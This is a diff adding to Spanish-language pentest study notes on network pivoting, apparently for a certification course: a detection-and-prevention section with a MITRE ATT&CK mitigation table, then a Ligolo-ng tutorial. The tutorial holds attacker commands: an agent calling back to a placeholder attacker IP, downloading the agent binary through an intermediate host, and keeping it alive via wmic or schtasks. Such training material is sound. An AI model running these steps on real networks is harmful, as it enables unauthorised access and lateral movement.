@@ -1289,6 +1289,138 @@ Reduce efectos visuales, wallpaper y animaciones, para priorizar ancho de banda 
 - Para probar esta tecnica en un laboratorio personal sin tener una maquina Windows dedicada: usar las **VMs de evaluacion gratuitas de Microsoft (90 dias)** desde https://developer.microsoft.com/en-us/windows/downloads/virtual-machines/, configuradas con recursos minimos (3-4GB RAM, 2 CPU, efectos visuales desactivados) para no afectar el rendimiento del host.
 - Windows Defender puede marcar el zip de SocksOverRDP como herramienta ofensiva al descargarlo (ver exclusion de Defender arriba).
 - **Tomar un snapshot de la VM antes de instalar las herramientas**, para poder revertir rapido si algo sale mal o se quiere repetir la prueba desde cero.
+# Detection & Prevention
+## Setting a Baseline
+
+Antes de detectar anomalías hay que documentar qué es "normal". Auditar periódicamente (cada pocos meses o al menos anual):
+
+- Registros DNS, backups de dispositivos de red, configuraciones DHCP
+- Inventario completo de aplicaciones
+- Lista de todos los hosts empresariales y su ubicación
+- Usuarios con permisos elevados
+- **Lista de hosts dual-homed** (más de una interfaz de red) — directamente relevante porque es el patrón que se explota en pivoting
+- Diagrama de red visual actualizado (herramientas: Netbrain, diagrams.net)
+
+## Personas, Procesos y Tecnología
+
+**Personas:** el usuario suele ser el eslabón más débil. MFA (algo que tienes + algo que sabes + algo que eres + ubicación) especialmente en cuentas administrativas. Concientización continua.
+
+>[!Example]
+>Caso BYOD: un empleado usando su equipo personal con malware (p. ej. de un torrent) puede convertirse en el vector de pivoting hacia la red corporativa si se conecta a la red de la oficina.
+
+**Procesos:** políticas de monitoreo/gestión de activos, auditorías de hosts, control de acceso (alta/baja de cuentas), gold images para aprovisionar equipos, change management (quién hizo qué y cuándo).
+
+**Tecnología:** revisión periódica de misconfiguraciones y amenazas emergentes; parchar o mitigar con criterio de riesgo aceptado (balance del triángulo CIA).
+
+## Perímetro hacia adentro (ejercicio mental)
+
+**Preguntas clave externas:** qué se protege, qué es el perímetro, qué está expuesto a Internet, cómo detectar/alertar a tiempo, confianzas con terceros, mecanismos de autenticación usados, si hay gestión Out-of-Band (OOB), si existe plan de Disaster Recovery.
+
+**Preguntas clave internas:** hosts expuestos a Internet en DMZ y bien hardenizados, uso de IDS/IPS, segmentación por equipos/redes de producción vs. gestión, correlación de logs (SIEM), IDS/IPS a nivel host.
+
+## Mapeo MITRE ATT&CK
+
+>[!Important]
+>Tabla importante para el examen.
+
+| TTP | MITRE Tag | Mitigación clave |
+|---|---|---|
+| External Remote Services | T1133 | Firewall de segmentación del perímetro; bloquear tráfico interno saliente no autorizado hacia internet; requerir VPN/ubicación lógica dentro de la red antes de dar acceso a servicios internos |
+| Remote Services | T1021 | MFA en SSH/RDP; limitar qué cuentas tienen acceso remoto y separar funciones; exponer gestión de infraestructura (routers/switches) solo por red Out-of-Band (OOB) |
+| Use of Non-Standard Ports | T1571 | Baseline de puertos/protocolos normales del entorno; IDS/IPS para detectar HTTP/HTTPS corriendo en puertos atípicos (ej. 444 en vez de 443) |
+| Protocol Tunneling | T1572 | Bloquear resolución DNS saliente no autorizada (solo permitir hacia el DNS server propio); monitorear *beaconing* — patrones periódicos de tráfico incluso cifrado, típico de canales C2 |
+| Proxy Use | T1090 | Allowlist de dominios/IPs permitidos en vez de solo blocklist; conocimiento profundo del netflow normal del entorno |
+| LOTL (Living Off The Land) | N/A | Baseline de comportamiento normal de usuarios/red; EDR/AV bien configurado; SIEM correlacionando logs de host + infraestructura |
+# Pivoting with Ligolo-ng
+
+## Concepto
+
+Herramienta de pivoting/tunneling escrita en Go que reemplaza el modelo SOCKS+proxychains por una **interfaz TUN real** respaldada por una pila de red userland (gVisor) en la máquina atacante. En vez de interceptar llamadas `connect()` vía `LD_PRELOAD` (como proxychains), el kernel del atacante ve la red interna como ruteable de forma nativa a través de una interfaz virtual — por eso soporta TCP, UDP e ICMP real (ping funciona), y herramientas como nmap corren "normal" sin el prefijo `proxychains`.
+
+>[!Warning]
+>**Limitación importante:** aunque se pueda correr `nmap -sS`, el *agente* no tiene privilegios para reenviar paquetes crudos — cualquier SYN scan se traduce en un `connect()` real de 3-way handshake en el extremo del agente. Por eso se recomienda usar `--unprivileged` y `-PE` con nmap para evitar falsos positivos, y preferir `-sT` explícito en vez de pelear con `-sS`.
+
+## Instalación / Compilación
+
+### En el atacante (proxy)
+
+```bash
+# Crear interfaz tun
+sudo ip tuntap add user $(whoami) mode tun ligolo
+sudo ip link set ligolo up
+
+# Levantar el proxy (certificado autofirmado)
+sudo ./proxy -selfcert
+```
+
+### Compilar el agente para Linux (estático, evita incompatibilidad de glibc)
+
+```bash
+CGO_ENABLED=0 GOOS=linux GOARCH=amd64 go build -ldflags="-s -w" -o agent cmd/agent/main.go
+```
+
+- `CGO_ENABLED=0` — desactiva cgo (lo que obliga al binario a depender de la glibc del sistema donde se compila); sin cgo, Go usa su propio resolver en Go puro, resultando en un binario estático sin dependencias de libc del host destino.
+- `-ldflags="-s -w"` — quita símbolos de debug/DWARF, reduce tamaño.
+
+### Compilar el agente para Windows (mismo principio)
+
+```bash
+GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -ldflags="-s -w" -o agent.exe cmd/agent/main.go
+```
+
+>[!Note]
+>También existen binarios precompilados en la página de releases de GitHub, normalmente ya estáticos de fábrica.
+
+## Uso básico (un solo pivote)
+
+```bash
+# En la víctima/pivote
+./agent -connect ATACANTE_IP:11601 -ignore-cert
+```
+
+En la consola del proxy: aparece una nueva sesión → repetir `session`, `ifconfig`, `autoroute`/`start`, `ip route add` con esa sesión. El mismo patrón se repite para un tercer salto (apuntando al segundo agente en vez del primero), etc.
+
+## Transferencia de binarios entre saltos
+
+Servir el `agent.exe`/`agent` desde el atacante con un servidor HTTP simple:
+
+```bash
+python3 -m http.server 8000
+```
+
+Y, si el host destino no tiene ruta directa al atacante, agregar también un listener para ese puerto sobre el agente intermedio (`listener_add --addr 0.0.0.0:8000 --to 127.0.0.1:8000 --tcp`), para poder descargarlo con:
+
+```powershell
+Invoke-WebRequest -Uri "http://IP_DEL_AGENTE_INTERMEDIO:8000/agent.exe" -OutFile agent.exe
+```
+
+## Comandos de gestión
+
+| Comando | Uso |
+|---|---|
+| `listener_list` | Lista todos los listeners activos (por agente) |
+| `listener_stop <ID>` | Detiene un listener específico |
+| `tunnel_list` | Lista sesiones/túneles activos y su interfaz asociada |
+| `interface_list` | Muestra las interfaces tun creadas y el estado de sus rutas (Active/Pending) |
+| `kill` (dentro de una sesión) | Termina remotamente la sesión del agente (desde Ligolo-ng 0.8) |
+
+## Troubleshooting
+
+Errores reales encontrados y su solución:
+
+1. **`GLIBC_2.34 / GLIBC_2.32 not found`** al correr el agente → el binario se compiló dinámico en un sistema con glibc más nueva que la del host destino. Solución: recompilar con `CGO_ENABLED=0` (ver sección de compilación) o usar el binario precompilado del release oficial.
+
+2. **Ping no funciona tras hacer `autoroute`/`start`** → verificar que:
+   - Se seleccionó la sesión correcta antes de correr `ifconfig`/`autoroute` (fácil confundirse de sesión en pivotes múltiples — los nombres de interfaz tipo `ens160`/`ens192` son Linux, `Ethernet0`/`Ethernet1 2` son Windows).
+   - La ruta realmente quedó aplicada: `interface_list` puede reportar rutas como "Pending" aunque el `tunnel_list` diga "Online" — en ese caso, agregar la ruta manualmente: `sudo ip route add <subred>/<mascara> dev <interfaz>`.
+   - Si dos interfaces tun terminan compartiendo el mismo prefijo exacto (ej. dos agentes con máscara `/16` sobre el mismo `172.16.0.0/16`), usar un prefijo más específico (`/24`) para el segmento nuevo, para que el kernel lo prefiera por longest-prefix-match sin pisar la ruta ya existente.
+   - Si el ICMP sigue sin responder pero la ruta está bien, probar conectividad con TCP en vez de ping (`nmap -sT -Pn --unprivileged -p445 <IP>`) — el agente sin privilegios de administrador en Windows puede no poder forjar paquetes ICMP crudos, aunque el túnel funcione perfecto para TCP.
+
+3. **`listen tcp 0.0.0.0:PUERTO: bind: address already in use`** al crear un `listener_add` — típicamente ocurre si la sesión del agente se reconectó (p. ej. por un blip de VPN) dejando un listener "huérfano" aún bindeado a nivel de sistema operativo en el agente, aunque `listener_list` ya no lo muestre. Solución simple: usar un puerto distinto para el nuevo listener en vez de pelear por liberar el anterior.
+
+4. **`Invoke-WebRequest` falla con `WebCmdletIEDomNotSupportedException`** al descargar el binario en Windows → ocurre porque sin especificar destino, intenta parsear la respuesta como DOM usando el motor de Internet Explorer (no disponible en Server Core/instalaciones mínimas). Solución: siempre usar `-OutFile nombre.exe` para guardar directo a disco sin intentar parseo.
+
+5. **El agente no sobrevive al cerrar la sesión SSH (Windows)** → Win32-OpenSSH asigna cada sesión a un Job Object; al cerrar la sesión, Windows mata todos sus procesos hijos, incluyendo cualquier proceso puesto en background con `Start-Process`/`start /B`. Para que sobreviva, lanzarlo desacoplado del Job Object vía `wmic process call create "ruta\agent.exe -connect IP:PUERTO -ignore-cert"` o una tarea programada de un solo disparo (`schtasks /create ... /sc once`).
 # Skill Assessment
 
 
